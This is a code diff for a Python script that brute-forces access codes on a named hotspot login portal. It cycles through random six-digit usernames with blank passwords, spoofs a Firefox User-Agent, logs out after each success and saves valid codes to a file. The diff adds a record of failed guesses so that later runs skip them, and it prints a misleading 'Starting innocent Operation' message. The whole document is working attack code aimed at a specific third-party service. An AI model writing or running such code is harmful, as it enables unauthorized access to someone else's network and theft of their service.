@@ -9,8 +9,21 @@ TARGET_DOMAIN = "http://www.kyawcopier.hotspot.com"
 TARGET_URL = f"{TARGET_DOMAIN}/login"
 LOGOUT_URL = f"{TARGET_DOMAIN}/logout"
 MAX_ATTEMPT = 500
+TRIED_FILE = "invalid_codes.txt"
 
-
+def load_tried_codes(file_path=TRIED_FILE):
+    """
+    Reads a file with one code per line and creates (code, code) tuples.
+    """
+    tried_codes = []
+    if os.path.exists(file_path): 
+        with open(file_path, "r", encoding="utf-8") as file:
+            for line in file:
+                code = line.strip()
+                if code:  # Ignores empty lines
+                    tried_codes.append(code)
+    return tried_codes
+    
 
 def check_credentials(session, username, password):
     """
@@ -67,7 +80,11 @@ def force_logout(url=LOGOUT_URL):
         print(f"[!] Logout Failed, Status Code :{response.status_code}")
         
 if __name__ == "__main__":
- 
+    # Load used codes
+    tried_codes = load_tried_codes(TRIED_FILE)
+    
+    print(f"[+] Loaded {len(tried_codes)} from {TRIED_FILE}")
+    
     session = requests.Session()
     session.headers.update({
         "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0"
@@ -77,6 +94,8 @@ if __name__ == "__main__":
     
     for _ in range(MAX_ATTEMPT):
         username = f"{secrets.randbelow(1000000):06d}"
+        if username in tried_codes:
+            continue
         #username = "463628"
         # password is blank for kyaw copier only
         password = ""
@@ -85,21 +104,28 @@ if __name__ == "__main__":
         #password = username
         
         try:
+            print("[+] Starting innocent Operation.")
             is_valid = check_credentials(session, username, password)
             if is_valid:
                 print(f"[+] VALID: {username}")
                 results["valid"].append(username)
                 force_logout()
+                with open("valid_codes.txt", "a") as f:
+                    f.write(f"{username}\n")
             else:
-                print(f"[-] INVALID: {username}")
+                #print(f"[-] INVALID: {username}")
                 results["invalid"].append(username)
         except Exception as e:
             print(f"[!] ERROR testing {username}: {e}")
-
-    # Save valid codes to a separate output file
-    with open("valid_codes.txt", "w", encoding="utf-8") as f:
-        for code in results["valid"]:
-            f.write(f"{code}\n")
+        except KeyboardInterrupt:
+            print(f"[+] User Exited!")
+        finally:
+            # save invalid codes so that it skip tried codes
+            with open("invalid_codes.txt", "w", encoding="utf-8") as f:
+                for code in results["invalid"]:
+                    f.write(f"{code}\n")
+                    
+    
 
     print("\n--- Summary ---")
     print(f"Valid: {len(results['valid'])} (saved to valid_codes.txt)")
